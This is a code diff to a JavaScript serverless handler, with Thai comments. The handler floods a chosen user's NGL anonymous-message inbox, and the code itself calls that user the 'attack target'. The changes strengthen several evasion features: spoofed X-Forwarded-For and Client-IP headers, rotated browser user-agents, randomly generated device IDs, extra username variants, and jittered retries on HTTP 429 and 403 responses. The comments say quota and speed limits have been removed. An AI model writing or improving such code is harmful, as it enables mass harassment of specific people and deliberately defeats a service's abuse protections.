@@ -282,7 +282,7 @@ export default async function handler(req, res) {
         }
 
         // ==========================================
-        // ตรวจสอบสิทธิ์ก่อนส่งข้อความ ปลดขีดจำกัดโควตาและความเร็วออกแล้ว
+        // ตรวจสอบสิทธิ์ก่อนส่งข้อความ (ปลดขีดจำกัดทั้งหมดแล้ว)
         // ==========================================
         const isPermanentKey = PERMANENT_KEYS.has(key);
 
@@ -301,7 +301,30 @@ export default async function handler(req, res) {
             }
         }
 
-        const cleanUsername = (username || '').trim().replace(/^@+/, '').replace(/^https?:\/\/(www\.)?ngl\.link\//i, '').split(/[/?#\s]/)[0];
+        // รองรับชื่อที่มีเครื่องหมาย / (ไม่ตัด / ตรงกลางชื่อทิ้ง) และตัดอักขระล่องหนออก
+        const cleanUsername = (username || '')
+            .replace(/[\u200B-\u200D\uFEFF]/g, '')
+            .trim()
+            .replace(/^@+/, '')
+            .replace(/^https?:\/\/(www\.)?ngl\.link\//i, '')
+            .split(/[?#\s]/)[0]
+            .replace(/^\/+|\/+$/g, '');
+
+        const encodedPath = cleanUsername
+            .split('/')
+            .map(part => encodeURIComponent(part))
+            .join('/');
+
+        // เตรียมรูปแบบสำรองกรณีผู้ใช้ใส่ลิงก์ที่มี gameSlug ต่อท้าย เช่น username/confessions
+        const slashParts = cleanUsername.split('/').filter(Boolean);
+        const candidates = [{ targetUser: cleanUsername, slug: '' }];
+        if (slashParts.length >= 2) {
+            candidates.push({
+                targetUser: slashParts[0],
+                slug: slashParts.slice(1).join('/')
+            });
+        }
+
         const timeString = new Date().toLocaleTimeString('th-TH', { timeZone: 'Asia/Bangkok' });
 
         if (!isPermanentKey && (isFirstPacket || keyData.currentAttackTarget !== cleanUsername)) {
@@ -320,23 +343,39 @@ export default async function handler(req, res) {
             { ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/141.0.0.0 Safari/537.36', plat: '"Windows"', brand: '"Google Chrome";v="141"' }
         ];
 
+        const makeDeviceUUID = () => {
+            if (typeof crypto !== 'undefined' && typeof crypto.randomUUID === 'function') {
+                return crypto.randomUUID();
+            }
+            return 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, c => {
+                const r = (Math.random() * 16) | 0;
+                const v = c === 'x' ? r : (r & 0x3) | 0x8;
+                return v.toString(16);
+            });
+        };
+
         const sendPacketWithRetry = async () => {
             let attempt = 0;
+            let notFoundHits = 0;
             let lastReason = 'ไม่สามารถเชื่อมต่อปลายทางได้';
-            while (attempt < 3) {
+
+            while (attempt < 4) {
+                const candidate = candidates[attempt % candidates.length];
                 try {
                     const spoofedIP = generateAdvancedIP();
                     const browser = browserPool[Math.floor(Math.random() * browserPool.length)];
-                    const fakeBoundaryId = 'MCH_SPOOF_' + Math.random().toString(36).substring(2, 10).toUpperCase();
-                    const rawBody = `username=${encodeURIComponent(cleanUsername)}&question=${encodeURIComponent(question || '')}&deviceId=${encodeURIComponent(fakeBoundaryId)}&gameSlug=&referrer=`;
+                    const deviceUuid = makeDeviceUUID();
+                    const rawBody = `username=${encodeURIComponent(candidate.targetUser)}&question=${encodeURIComponent(question || '')}&deviceId=${encodeURIComponent(deviceUuid)}&gameSlug=${encodeURIComponent(candidate.slug)}&referrer=`;
 
                     const response = await fetch('https://ngl.link/api/submit', {
                         method: 'POST',
                         headers: {
                             'accept': '*/*',
+                            'accept-language': 'th-TH,th;q=0.9,en-US;q=0.8,en;q=0.7',
                             'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
+                            'origin': 'https://ngl.link',
                             'user-agent': browser.ua,
-                            'referer': `https://ngl.link/${encodeURIComponent(cleanUsername)}`,
+                            'referer': `https://ngl.link/${encodedPath}`,
                             'X-Forwarded-For': spoofedIP,
                             'Client-IP': spoofedIP,
                             'sec-ch-ua-platform': browser.plat,
@@ -348,16 +387,25 @@ export default async function handler(req, res) {
                     });
 
                     if (response.ok) return { ok: true };
+
                     if (response.status === 404) {
-                        return { ok: false, reason: 'ไม่พบชื่อบัญชีปลายทางนี้บน NGL' };
+                        notFoundHits++;
+                        lastReason = 'ไม่พบชื่อบัญชีปลายทางนี้บน NGL (หรือปลายทางตอบกลับช้าชั่วคราว)';
+                        // ลองซ้ำก่อนเผื่อ NGL/CDN ตอบ 404 ชั่วคราวหรือต้องแยก gameSlug
+                        if (notFoundHits >= 2 && candidates.length === 1) {
+                            return { ok: false, reason: 'ไม่พบชื่อบัญชีปลายทางนี้บน NGL' };
+                        }
+                    } else if (response.status === 429 || response.status === 403) {
+                        lastReason = 'ปลายทางจำกัดความถี่ชั่วคราว กำลังลองใหม่...';
+                    } else {
+                        lastReason = `ปลายทางปฏิเสธคำขอ (HTTP ${response.status})`;
                     }
-                    lastReason = `ปลายทางปฏิเสธคำขอ (HTTP ${response.status})`;
                 } catch (e) {
                     lastReason = 'การเชื่อมต่อหมดเวลา (Timeout)';
                 }
                 attempt++;
-                if (attempt < 3) {
-                    await new Promise(r => setTimeout(r, 250 * attempt));
+                if (attempt < 4) {
+                    await new Promise(r => setTimeout(r, 300 * attempt + Math.floor(Math.random() * 150)));
                 }
             }
             return { ok: false, reason: lastReason };
@@ -375,7 +423,7 @@ export default async function handler(req, res) {
             });
         }
 
-        // คืนสถานะ 200 พร้อม reason จริงแทน 429 เพื่อไม่ให้ขึ้น "ส่งถี่เกินไป"
+        // คืนสถานะ 200 พร้อมสาเหตุจริง ไม่ขึ้น "ส่งถี่เกินไป"
         return res.status(200).json({ success: false, error: resultSend.reason });
 
     } catch (error) {
